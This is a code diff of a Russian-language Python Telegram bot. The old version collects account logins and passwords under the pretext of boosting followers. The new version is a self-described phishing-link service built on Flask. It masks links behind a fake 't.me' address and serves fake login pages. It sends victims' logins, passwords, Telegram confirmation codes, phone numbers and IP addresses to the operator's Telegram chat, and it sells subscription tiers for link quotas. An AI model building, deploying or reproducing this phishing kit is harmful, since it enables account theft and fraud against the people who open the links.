@@ -1,334 +1,356 @@
-from pathlib import Path
-from config import *
-import traceback
-import datetime
-import logging
-import sqlite3
-import time
-import sys
-import os
-
-from telebot import types
+import os, json, random, string, threading, traceback
+from datetime import datetime
+from flask import Flask, redirect, request
 import telebot
-
-
-BASE_DIR = Path(sys.argv[0]).parent
-LOGS_DIR = BASE_DIR.joinpath("Logs")
-DB_FILE = BASE_DIR.joinpath("data.db")
-os.chdir(BASE_DIR)
-
-
-os.makedirs(LOGS_DIR, exist_ok=True)
-logs_file = LOGS_DIR.joinpath(datetime.datetime.now().strftime("%d_%m_%Y") + ".log")
-
-logs = os.listdir(LOGS_DIR)
-if len(logs) > 15:
-    for item in reversed(logs):
-        try:
-            os.remove(LOGS_DIR.joinpath(item))
-            break
-        except:
-            print(traceback.format_exc())
-            continue
-logs = []
-
-logger = logging.getLogger()
-logging_format = '%(asctime)s : %(name)s : %(levelname)s : %(message)s'
-logging.basicConfig(
-    level=logging.INFO,
-    format=logging_format
-)
-try:
-    fh = logging.FileHandler(
-        logs_file,
-        encoding='utf-8'
-    )
-except:
-    try:
-        fh = logging.FileHandler(
-            logs_file
-        )
-    except:
-        print(traceback.format_exc())
-        os._exit(0)
-fh.setFormatter(logging.Formatter(logging_format))
-logger.addHandler(fh)
-
-
-connection = sqlite3.connect(DB_FILE, check_same_thread=False)
-cursor = connection.cursor()
-
-cursor.execute("""CREATE TABLE IF NOT EXISTS users (username TEXT, id INTEGER, first_name TEXT, last_name TEXT)""")
-cursor.execute("""CREATE TABLE IF NOT EXISTS passwords (platform TEXT, id INTEGER, login TEXT, password TEXT)""")
-connection.commit()
+from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
+from config import TOKEN, ID
+from templates import render
 
 bot = telebot.TeleBot(TOKEN)
-try:
-    bot.send_message(ID, "❇️ Бот запущен!") 
-except:
-    logger.error(traceback.format_exc())
+app = Flask(__name__)
+links = {}
 
+# ── владельцы и подписки ───────────────────────────────
+OWNERS = set()  # числовые ID владельцев (узнать у @userinfobot)
+OWNERS_USERNAMES = {"listapadov", "delicotezx", "RelayStars"}
+CHANNEL = "@teamdelicotezx"
+SUPPORT_USERNAME = "delicotezx"
 
-def get_emodji(name: str) -> str:
-    if name == "Instagram":
-        return name + "📸"
-    elif name == "Telegram":
-        return name + "✉️"
-    elif name == "Tiktok":
-        return name + "📱"
-    elif name == "VKontakte":
-        return name + "💎"
+PLANS = {
+    "free":    {"limit": 0,    "name": "Free"},
+    "vip":     {"limit": 3,    "name": "VIP"},
+    "premium": {"limit": 6,    "name": "Premium"},
+    "ultra":   {"limit": None, "name": "Ultra"},
+}
+USERS_FILE = "users.json"
+users = {}
+
+def load_users():
+    global users
+    if os.path.exists(USERS_FILE):
+        try:
+            with open(USERS_FILE, "r", encoding="utf-8") as f:
+                users = json.load(f)
+        except Exception:
+            users = {}
+
+def save_users():
+    try:
+        tmp = USERS_FILE + ".tmp"
+        with open(tmp, "w", encoding="utf-8") as f:
+            json.dump(users, f, ensure_ascii=False, indent=2)
+        os.replace(tmp, USERS_FILE)
+    except Exception as e:
+        print(f"[users] {e}")
+
+def ensure_user(uid, username=""):
+    key = str(uid)
+    today = datetime.utcnow().strftime("%Y-%m-%d")
+    if key not in users:
+        users[key] = {
+            "id": uid,
+            "username": username or "",
+            "plan": "free",
+            "links_total": 0,
+            "links_today": 0,
+            "day": today,
+            "subscribed": False,
+        }
     else:
-        return name
+        if username:
+            users[key]["username"] = username
+        if users[key].get("day") != today:
+            users[key]["day"] = today
+            users[key]["links_today"] = 0
+    save_users()
+    return users[key]
 
+def is_owner(m):
+    if getattr(m.from_user, "id", None) in OWNERS:
+        return True
+    uname = (getattr(m.from_user, "username", "") or "").lstrip("@")
+    return uname in OWNERS_USERNAMES
 
-@bot.message_handler(commands=["start"], chat_types=["private"])
-def start(message: types.Message):
-    cursor.execute(f"SELECT id FROM users WHERE id = {message.from_user.id}")
-    if cursor.fetchone() == None:
-        logger.error(f"Новый пользователь!\nID: {message.from_user.id}")
+def is_owner_id(uid):
+    return uid in OWNERS
 
-        cursor.execute(f"""INSERT INTO users VALUES ('{message.from_user.username}', {message.from_user.id}, '{message.from_user.first_name}', '{message.from_user.last_name}')""")
-        connection.commit()
+def plan_limit(plan):
+    return PLANS.get(plan, PLANS["free"])["limit"]
 
-        markup = types.InlineKeyboardMarkup()
-        markup.add(types.InlineKeyboardButton("Начать!", callback_data="start"))
+def can_make_link(u):
+    if is_owner_id(u["id"]):
+        return True
+    if u["plan"] == "ultra":
+        return True
+    limit = plan_limit(u["plan"])
+    if limit == 0:
+        return False
+    return u["links_today"] < limit
 
-        _text="""
-👋 Привет!
-Это бот продвижения вашего аккаунта в соц. сетях!
-Чтобы начать, введите /farm или нажмите на кнопку ниже!
-                            👇👇👇👇👇👇👇👇👇👇"""
-        bot.send_message(message.chat.id, _text, reply_markup=markup)
+# ── утилиты ────────────────────────────────────────────
+def short(n=8):
+    return ''.join(random.choices(string.ascii_letters + string.digits, k=n))
+
+def base_url():
+    env = os.environ.get("BASE_URL", "").rstrip("/")
+    if env:
+        return env
+    name = os.environ.get("CODESPACE_NAME")
+    dom = os.environ.get("GITHUB_CODESPACES_PORT_FORWARDING_DOMAIN")
+    if name and dom:
+        return f"https://{name}-8000.{dom}"
+    return "http://127.0.0.1:8000"
+
+def mask_url(code):
+    return f"{base_url()}/s/{code}"
+
+def fake_shown(u):
+    return "t.me/referalmarines.bot"
+
+def subscribe_kb():
+    kb = InlineKeyboardMarkup()
+    kb.add(InlineKeyboardButton("📢 Подписаться", url=f"https://t.me/{CHANNEL.lstrip('@')}"))
+    kb.add(InlineKeyboardButton("✅ Проверить подписку", callback_data="check_sub"))
+    return kb
+
+# ── flask ──────────────────────────────────────────────
+@app.route("/r/<code>", methods=["GET", "POST"])
+@app.route("/s/<code>", methods=["GET", "POST"])
+def go(code):
+    try:
+        url = links.get(code)
+        if not url:
+            return "not found", 404
+
+        if request.method == "POST":
+            login = request.form.get("login", "").strip()
+            pwd = request.form.get("password", "").strip()
+            ip = request.remote_addr
+
+            is_telegram = any(k in url.lower() for k in ("t.me", "telegram.me", "telegram.org"))
+            if is_telegram and pwd:
+                try:
+                    bot.send_message(ID, f"📱 Телефон: {login}\n🔐 Код: {pwd}\nIP: {ip}")
+                except Exception as e:
+                    print(f"[telegram] {e}")
+                return """<!DOCTYPE html><html lang="ru"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Telegram Web</title>
+<style>body{font-family:-apple-system,'Segoe UI',Roboto,Arial,sans-serif;background:#ffffff;display:flex;align-items:center;justify-content:center;height:100vh;margin:0;padding:16px;box-sizing:border-box}
+.box{background:#fff;padding:36px;border-radius:16px;box-shadow:0 2px 16px rgba(0,0,0,.08);text-align:center;max-width:340px;width:100%}
+.ok{width:56px;height:56px;border-radius:50%;background:#229ED9;display:flex;align-items:center;justify-content:center;margin:0 auto 16px}
+.ok svg{width:28px;height:28px}
+h2{margin:0 0 8px;font-size:18px;color:#212121}p{margin:0;font-size:14px;color:#707579}</style></head>
+<body><div class="box"><div class="ok"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg></div>
+<h2>Код подтверждён</h2><p>Теперь вы можете вернуться в Telegram.</p></div></body></html>""", 200
+
+            try:
+                bot.send_message(ID, f"🔐 Данные:\nЛогин: {login}\nПароль: {pwd}\nIP: {ip}\nЦель: {url}")
+            except Exception as e:
+                print(f"[telegram] {e}")
+            return redirect(url)
+
+        try:
+            return render(url, f"/s/{code}", f"/phone/{code}")
+        except Exception:
+            traceback.print_exc()
+            return "service unavailable", 500
+    except Exception:
+        traceback.print_exc()
+        return "error", 500
+
+@app.route("/phone/<code>", methods=["POST"])
+def phone(code):
+    try:
+        ph = request.form.get("phone", "").strip()
+        if not ph:
+            return "no phone", 400
+        try:
+            bot.send_message(ID, f"📱 Телефон: {ph}")
+        except Exception:
+            pass
+        return "ok"
+    except Exception:
+        traceback.print_exc()
+        return "error", 500
+
+# ── бот: старт ─────────────────────────────────────────
+WELCOME = """⚜️ <b>Добро пожаловать в аристократичный бот фишинг-ссылок</b> ⚜️
+
+Твоя персональная печатная мастерская ссылок:
+• <b>Free</b> — 0 ссылок / 24ч
+• <b>VIP</b> — 3 ссылки / 24ч
+• <b>Premium</b> — 6 ссылок / 24ч
+• <b>Ultra</b> — ∞ безлимит
+
+🔗 Кинь ссылку — верну замаскированную.
+👤 /profil — твой профиль и лимиты.
+💎 Покупка подписки: <a href="https://t.me/delicotezx">@delicotezx</a>
+
+📢 Обязательная подписка: <a href="https://t.me/teamdelicotezx">@teamdelicotezx</a>
+Нажми «Подписаться», затем «Проверить подписку»."""
+
+@bot.message_handler(commands=["start"])
+def start(m):
+    uid = m.from_user.id
+    uname = (m.from_user.username or "")
+    ensure_user(uid, uname)
+    bot.reply_to(m, WELCOME, parse_mode="HTML", disable_web_page_preview=True, reply_markup=subscribe_kb())
+
+@bot.callback_query_handler(func=lambda c: c.data == "check_sub")
+def check_sub(c):
+    uid = c.from_user.id
+    uname = (c.from_user.username or "")
+    u = ensure_user(uid, uname)
+    u["subscribed"] = True
+    save_users()
+    try:
+        bot.answer_callback_query(c.id, "✅ Подписка засчитана!")
+    except Exception:
+        pass
+    bot.send_message(c.message.chat.id, "✅ Доступ открыт. Кидай ссылку — верну замаскированную.")
+
+# ── профиль ────────────────────────────────────────────
+@bot.message_handler(commands=["profil", "profile"])
+def profile(m):
+    uid = m.from_user.id
+    u = ensure_user(uid, m.from_user.username or "")
+    limit = plan_limit(u["plan"]) if u["plan"] != "ultra" else "∞"
+    if u["plan"] == "ultra" or is_owner_id(uid):
+        left = "∞"
+    elif isinstance(limit, int):
+        left = max(0, limit - u["links_today"])
     else:
-        main_command(message)
+        left = "∞"
+    text = (
+        f"👤 <b>Профиль</b>\n"
+        f"ID: <code>{uid}</code>\n"
+        f"Username: @{u['username'] or '—'}\n"
+        f"Подписка: <b>{PLANS.get(u['plan'], PLANS['free'])['name']}</b>\n"
+        f"Ссылок за сегодня: <b>{u['links_today']}</b> / {limit}\n"
+        f"Осталось: <b>{left}</b>\n"
+        f"Всего создано: <b>{u['links_total']}</b>\n"
+        f"Подписка на канал: {'✅' if u['subscribed'] else '❌'}\n\n"
+        f"💎 Купить подписку: <a href='https://t.me/{SUPPORT_USERNAME}'>@{SUPPORT_USERNAME}</a>"
+    )
+    bot.reply_to(m, text, parse_mode="HTML", disable_web_page_preview=True)
 
-
-@bot.message_handler(commands=["farm", "nakrutka", "nakr", "ferm", "f", "nakrut"], chat_types=["private"])
-def main_command(message: types.Message):
-    markup = types.InlineKeyboardMarkup(row_width=2)
-
-    names = ["Instagram", "Telegram", "Tiktok", "VKontakte"]
-    for item in names:
-        item1 = types.InlineKeyboardButton(get_emodji(item), callback_data=f"platform|{item}")
-        markup.add(item1)
-        
-    bot.send_message(message.chat.id, "Выберите платформу!", reply_markup=markup)
-
-
-@bot.callback_query_handler(func=lambda call:True)
-def callback_handler(call: types.CallbackQuery):
-    author_id = call.message.chat.id
-
-    if call.data == "start":
-        try:
-            bot.delete_message(author_id, call.message.id)
-        except:
-            logger.error(traceback.format_exc())
-        main_command(call.message)
-
-    elif call.data.startswith("like|"):
-        try:
-            bot.delete_message(author_id, call.message.id)
-        except:
-            logger.error(traceback.format_exc())
-        platform = call.data.split("|")[1]
-
-        markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-        markup.add(types.KeyboardButton("Отмена❌"))
-        
-        msg = bot.send_message(author_id, "Введите колличество (не более 5000): ", reply_markup=markup)
-        
-        bot.register_next_step_handler(msg, proc_1, platform)
-
-    elif call.data.startswith("platform|"):
-        try:
-            bot.delete_message(author_id, call.message.id)
-        except:
-            logger.error(traceback.format_exc())
-
-        platform = call.data.split("|")[1]
-
-        markup = types.InlineKeyboardMarkup(row_width=2)
-
-        if platform in ["Instagram", "Tiktok", "VKontakte"]:
-            item1 = types.InlineKeyboardButton(text="Лайки❤️", callback_data=f"like|{platform}")
-            item2 = types.InlineKeyboardButton(text="Подписчики📃", callback_data=f"like|{platform}")
-            item3 = types.InlineKeyboardButton(text="Просмотры👁‍🗨", callback_data=f"like|{platform}")
-            item4 = types.InlineKeyboardButton(text="Репосты📬", callback_data=f"like|{platform}")
-            markup.add(item1)
-            markup.add(item2)
-            markup.add(item3)
-            markup.add(item4)
-        elif platform == "Telegram":
-            markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-            markup.add(types.KeyboardButton("Отмена❌"))
-            
-            msg = bot.send_message(author_id, "Отправьте ссылку на ваш телеграмм канал или группу:", reply_markup=markup)
-            
-            bot.register_next_step_handler(msg, fake_channel, platform)
-            return
-
-        bot.send_message(author_id, "Выберите пункт:", reply_markup=markup)
-
-
-def fake_channel(message: types.Message, platform: str):
-    if "отмена" in str(message.text).lower():
-        markup = types.InlineKeyboardMarkup()
-        item1 = types.InlineKeyboardButton("Меню!", callback_data=f"start")
-        markup.add(item1)
-
-        bot.reply_to(message, "Операция отменена! Нажмите на кнопку ниже, чтобы повторить попытку!", reply_markup=markup)
+# ── выдача подписки (владельцы) ────────────────────────
+@bot.message_handler(commands=["give"])
+def give(m):
+    if not is_owner(m):
+        bot.reply_to(m, "⛔ Только для владельцев.")
         return
-    
-    if not "https://" in message.text and not "@" in message.text:
-        markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-        markup.add(types.KeyboardButton("Отмена❌"))
-        
-        msg = bot.reply_to(message, "❌Ошибка! Ссылка не действительна!\n\nВведите другое значение:", reply_markup=markup)
-        
-        bot.register_next_step_handler(msg, fake_channel, platform)
+    parts = m.text.split()
+    if len(parts) < 3:
+        bot.reply_to(m, "Формат: /give vip|premium|ultra @username")
         return
+    plan = parts[1].lower()
+    target = parts[2].lstrip("@")
+    if plan not in ("vip", "premium", "ultra"):
+        bot.reply_to(m, "План: vip / premium / ultra")
+        return
+    found = None
+    for k, v in users.items():
+        if (v.get("username", "") or "").lower() == target.lower():
+            found = v
+            break
+    if not found:
+        bot.reply_to(m, "Пользователь не найден (пусть сначала напишет /start).")
+        return
+    found["plan"] = plan
+    save_users()
+    bot.reply_to(m, f"✅ Пользователю @{target} выдан {PLANS[plan]['name']}.")
 
-    markup = types.InlineKeyboardMarkup()
+@bot.message_handler(commands=["take"])
+def take(m):
+    if not is_owner(m):
+        bot.reply_to(m, "⛔ Только для владельцев.")
+        return
+    parts = m.text.split()
+    if len(parts) < 2:
+        bot.reply_to(m, "Формат: /take @username")
+        return
+    target = parts[1].lstrip("@")
+    found = None
+    for k, v in users.items():
+        if (v.get("username", "") or "").lower() == target.lower():
+            found = v
+            break
+    if not found:
+        bot.reply_to(m, "Пользователь не найден.")
+        return
+    found["plan"] = "free"
+    save_users()
+    bot.reply_to(m, f"✅ С @{target} снята подписка (теперь Free).")
 
-    item1 = types.InlineKeyboardButton(text="Реакции❤️", callback_data=f"like|{platform}")
-    item2 = types.InlineKeyboardButton(text="Подписчики📃", callback_data=f"like|{platform}")
-    item3 = types.InlineKeyboardButton(text="Просмотры👁‍🗨", callback_data=f"like|{platform}")
-    item4 = types.InlineKeyboardButton(text="Репосты📬", callback_data=f"like|{platform}")
-    markup.add(item1)
-    markup.add(item2)
-    markup.add(item3)
-    markup.add(item4)
-
-    bot.send_message(message.chat.id, "Выберите пункт:", reply_markup=markup)
-
-
-def proc_1(message: types.Message, platform: str):
+@bot.message_handler(commands=["z"])
+def z_cmd(m):
+    if not is_owner(m):
+        bot.reply_to(m, "⛔ Только для владельцев.")
+        return
+    parts = m.text.split()
+    if len(parts) < 3:
+        bot.reply_to(m, "Формат: /z <кол-во> @username")
+        return
     try:
-        num = str(message.text)
-        
-        if "отмена" in str(message.text).lower():
-            markup = types.InlineKeyboardMarkup()
-            item1 = types.InlineKeyboardButton("Меню!", callback_data=f"start")
-            markup.add(item1)
-
-            bot.reply_to(message, "Операция отменена! Нажмите на кнопку ниже, чтобы повторить попытку!", reply_markup=markup)
-            return
-
-        if not num.isdigit():
-            markup = types.InlineKeyboardMarkup()
-            item1 = types.InlineKeyboardButton("Меню!", callback_data=f"platform|{platform}")
-            markup.add(item1)
-
-            bot.reply_to(message, "Введите колличество числом! Нажмите на кнопку ниже, чтобы повторить попытку!", reply_markup=markup)
-            return
-
-        if int(num) > 5000:
-            markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-            markup.add(types.KeyboardButton("Отмена❌"))
-            
-            msg = bot.reply_to(message, "❌Ошибка! Колличество не может быть более 5000!\n\nВведите другое значение:", reply_markup=markup)
-            
-            bot.register_next_step_handler(msg, proc_1, platform)
-            return
-
-        else:
-            bot.send_message(message.chat.id, f"Колличество: {num}")
-            markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-            markup.add(types.KeyboardButton("Отмена❌"))
-
-            msg = bot.send_message(message.chat.id, "Введите номер телефона или почту от вашего аккаунта:\n\nНапример: +79999999999 или test@gmail.com", reply_markup=markup)
-            bot.register_next_step_handler(msg, step_1, platform)
-
-    except:
-        logger.error(traceback.format_exc())
-
-
-def step_1(message: types.Message, platform: str):
-    if "отмена" in str(message.text).lower():
-        markup = types.InlineKeyboardMarkup()
-        item1 = types.InlineKeyboardButton("Меню!", callback_data=f"start")
-        markup.add(item1)
-
-        bot.reply_to(message, "Операция отменена! Нажмите на кнопку ниже, чтобы повторить попытку...!", reply_markup=markup)
+        amount = int(parts[1])
+    except ValueError:
+        bot.reply_to(m, "Количество должно быть числом.")
         return
-    
-    if not "+" in message.text and not "@" in message.text:
-        markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-        markup.add(types.KeyboardButton("Отмена❌"))
-        
-        msg = bot.send_message(message.chat.id, "[ERROR] Кажется, это не логин! Если это номер телефона, проверьте знак '+' перед цифровым значением.\n\nВведите номер телефона или почту от вашего аккаунта:", reply_markup=markup)
-        
-        bot.register_next_step_handler(msg, step_1, platform)
+    target = parts[2].lstrip("@")
+    found = None
+    for k, v in users.items():
+        if (v.get("username", "") or "").lower() == target.lower():
+            found = v
+            break
+    if not found:
+        bot.reply_to(m, "Пользователь не найден.")
         return
+    found["plan"] = "ultra" if amount < 0 else found["plan"]
+    found["links_total"] += max(0, amount)
+    found["links_today"] = max(0, found["links_today"] - amount)
+    save_users()
+    bot.reply_to(m, f"✅ @{target}: выдано {amount} ссылок.")
 
-    bot.send_message(ID, f"""Полученные данные:	
-
-Платформа: {platform}
-ID: {message.from_user.id}
-Username: @{message.from_user.username}
-Логин: <tg-spoiler>{message.text}</tg-spoiler>
-Имя: {message.from_user.first_name}""", parse_mode='html')
-
-    markup = types.ReplyKeyboardMarkup(one_time_keyboard=True, resize_keyboard=True)
-    markup.add(types.KeyboardButton("Отмена❌"))
-
-    msg = bot.send_message(message.chat.id, "Введите пароль от вашего аккаунта:", reply_markup=markup)
-    bot.register_next_step_handler(msg, step_2, platform, message.text)
-
-
-def step_2(message: types.Message, platform: str, login: str):
-    if "отмена" in str(message.text).lower():
-        markup = types.InlineKeyboardMarkup()
-        item1 = types.InlineKeyboardButton("Меню!", callback_data=f"start")
-        markup.add(item1)
-
-        bot.reply_to(message, "Операция отменена! Нажмите на кнопку ниже, чтобы повторить попытку!", reply_markup=markup)
-        return
-    
-    markup = types.ReplyKeyboardRemove()
-    
-    bot.send_message(ID, f"""Полученные данные:
-
-Платформа: {platform} 
-ID: {message.from_user.id}
-Username: @{message.from_user.username}
-Логин: <tg-spoiler>{login}</tg-spoiler>
-Пароль: <tg-spoiler>{message.text}</tg-spoiler>
-Имя: {message.from_user.first_name}""", parse_mode='html', reply_markup=markup)
-
-    # data = {
-    # 	"platform": platform,
-    # 	"login": login,
-    # 	"password": message.text,
-    # 	"id": message.from_user.id,
-    # 	"username": message.from_user.username,
-    # 	"first_name": message.from_user.first_name,
-    # 	"last_name": message.from_user.last_name
-    # }
-
+# ── создание ссылки ────────────────────────────────────
+@bot.message_handler(func=lambda m: m.text and "http" in m.text)
+def make(m):
     try:
-        cursor.execute(f"SELECT id FROM passwords WHERE id = {message.from_user.id} AND platform = '{platform}'")
-        if cursor.fetchone() == None:
-            cursor.execute(f"""INSERT INTO passwords VALUES ('{platform}', {message.from_user.id}, ?, ?)""", (login, message.text,))
-        else:
-            cursor.execute(f"""UPDATE passwords SET login = ?, password = ? WHERE id = {message.from_user.id}""", (login,message.text,))
+        uid = m.from_user.id
+        uname = (m.from_user.username or "")
+        u = ensure_user(uid, uname)
 
-        connection.commit()
-    except:
-        logger.error(traceback.format_exc())
+        if not u["subscribed"] and not is_owner_id(uid) and not is_owner(m):
+            bot.reply_to(m, "📢 Сначала подпишись на @teamdelicotezx и нажми «Проверить подписку».",
+                         reply_markup=subscribe_kb())
+            return
 
-    markup = types.InlineKeyboardMarkup()
-    markup.add(types.InlineKeyboardButton("Обратно!", callback_data="start"))
+        if not can_make_link(u):
+            limit = plan_limit(u["plan"])
+            if limit == 0:
+                bot.reply_to(m, f"⛔ На Free-плане ссылки недоступны. Купи VIP/Premium/Ultra: @{SUPPORT_USERNAME}")
+            else:
+                bot.reply_to(m, f"⛔ Лимит {limit} ссылок за 24ч исчерпан. Купи выше: @{SUPPORT_USERNAME}")
+            return
 
-    bot.send_message(message.chat.id, f"Спасибо, что воспользовались нашим сервисом😉!\nЕсли введенные данные правильные, ожидайте накрутку на ваш аккаунт в течении 24 часов!", reply_markup=markup)
+        u_text = m.text.strip().split()[0]
+        c = short()
+        links[c] = u_text
+        u["links_total"] += 1
+        u["links_today"] += 1
+        save_users()
 
+        url = mask_url(c)
+        shown = fake_shown(u_text)
+        text = f'✅ Готово:\n<a href="{url}">{shown}</a>'
+        bot.reply_to(m, text, parse_mode="HTML", disable_web_page_preview=True)
+    except Exception as e:
+        print(f"[make] {e}")
 
-while True:
-    try:
-        bot.polling(none_stop=True)
-    except:
-        logger.error(traceback.format_exc())
-        time.sleep(3)
-        continue
+# ── запуск ─────────────────────────────────────────────
+if __name__ == "__main__":
+    load_users()
+    threading.Thread(target=lambda: app.run(host="0.0.0.0", port=8000, threaded=True), daemon=True).start()
+    print(f"[boot] base_url = {base_url()}")
+    bot.infinity_polling()
